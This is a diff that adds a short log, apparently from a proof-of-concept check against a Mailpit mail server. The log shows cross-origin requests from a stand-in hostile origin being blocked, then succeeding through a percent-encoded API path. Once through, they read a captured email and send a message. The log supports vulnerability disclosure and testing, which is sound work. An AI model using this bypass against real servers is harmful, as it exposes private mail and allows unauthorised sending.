@@ -1,0 +1,7 @@
+exit code 0
+[control] ws /api/events Origin=http://evil.example -> HTTP 403
+[control] POST /api/v1/send Origin=http://evil.example -> HTTP 403
+[gap] ws /%61pi/events Origin=http://evil.example -> HTTP 101
+[gap] foreign-origin socket received new-message event: {"Type":"new","Data":{"ID":"3atAIMNrjSlKYaELIWL6Md","MessageID":"77ByNbVexd9xpY4Vc302XH@mailpit","Read":false,"From":{"Name":"","Address":"victim@corp.example"},"To":[{"Name":"","Address":"dev@corp.example"}],"Cc":[],"Bcc":[],"ReplyTo":[],"Subject":"SECRET-31db4013fc","Created":"2026-12-17T08:51:08.
+[gap] POST /%61pi/v1/send Origin=http://evil.example -> HTTP 200 b'{"ID":"54d3G10oYOAo1zGVjsQRwu"}\n'
+PROOF: OK
